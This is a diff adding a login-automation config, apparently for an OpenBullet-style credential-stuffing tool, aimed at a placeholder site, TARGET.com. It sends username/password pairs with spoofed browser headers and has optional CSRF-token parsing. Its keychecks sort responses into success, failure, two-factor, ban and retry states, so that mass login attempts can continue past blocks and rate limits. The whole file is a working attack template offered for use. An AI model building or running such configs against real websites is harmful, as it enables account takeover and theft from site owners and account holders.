@@ -1,0 +1,62 @@
+# ============================================
+# Basic Login Template - Form Submission
+# ============================================
+# Target: Standard username/password form
+# Type: URL-encoded form POST
+# ============================================
+
+# Step 1: Initial request to get cookies/tokens (optional)
+REQUEST GET "https://TARGET.com/login"
+  HEADER "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+  HEADER "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8"
+  HEADER "Accept-Language: en-US,en;q=0.5"
+  HEADER "Accept-Encoding: gzip, deflate, br"
+  HEADER "Connection: keep-alive"
+  HEADER "Upgrade-Insecure-Requests: 1"
+
+# Parse CSRF token if present (uncomment and adjust as needed)
+# PARSE "<SOURCE>" LR "csrf_token\" value=\"" "\"" -> VAR "CSRF"
+# PARSE "<SOURCE>" LR "name=\"_token\" value=\"" "\"" -> VAR "CSRF"
+
+# Step 2: Submit login credentials
+REQUEST POST "https://TARGET.com/login"
+  HEADER "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+  HEADER "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8"
+  HEADER "Accept-Language: en-US,en;q=0.5"
+  HEADER "Accept-Encoding: gzip, deflate, br"
+  HEADER "Content-Type: application/x-www-form-urlencoded"
+  HEADER "Origin: https://TARGET.com"
+  HEADER "Referer: https://TARGET.com/login"
+  HEADER "Connection: keep-alive"
+  CONTENT "username=<USER>&password=<PASS>"
+  # If CSRF: CONTENT "username=<USER>&password=<PASS>&_token=<CSRF>"
+
+# Step 3: Determine result
+KEYCHECK
+  KEYCHAIN SUCCESS OR
+    KEY "<SOURCE>" Contains "Welcome"
+    KEY "<SOURCE>" Contains "Dashboard"
+    KEY "<SOURCE>" Contains "Logout"
+    KEY "<SOURCE>" Contains "My Account"
+    KEY "<ADDRESS>" Contains "/dashboard"
+    KEY "<ADDRESS>" Contains "/home"
+    KEY "<ADDRESS>" Contains "/account"
+  KEYCHAIN FAILURE OR
+    KEY "<SOURCE>" Contains "Invalid"
+    KEY "<SOURCE>" Contains "incorrect"
+    KEY "<SOURCE>" Contains "Wrong password"
+    KEY "<SOURCE>" Contains "not found"
+    KEY "<SOURCE>" Contains "doesn't exist"
+  KEYCHAIN CUSTOM "2FA" OR
+    KEY "<SOURCE>" Contains "verification"
+    KEY "<SOURCE>" Contains "two-factor"
+    KEY "<SOURCE>" Contains "2FA"
+    KEY "<ADDRESS>" Contains "/2fa"
+  KEYCHAIN BAN OR
+    KEY "<RESPONSECODE>" EqualTo "403"
+    KEY "<SOURCE>" Contains "blocked"
+    KEY "<SOURCE>" Contains "banned"
+  KEYCHAIN RETRY OR
+    KEY "<RESPONSECODE>" EqualTo "429"
+    KEY "<RESPONSECODE>" EqualTo "503"
+    KEY "<RESPONSECODE>" EqualTo "502"
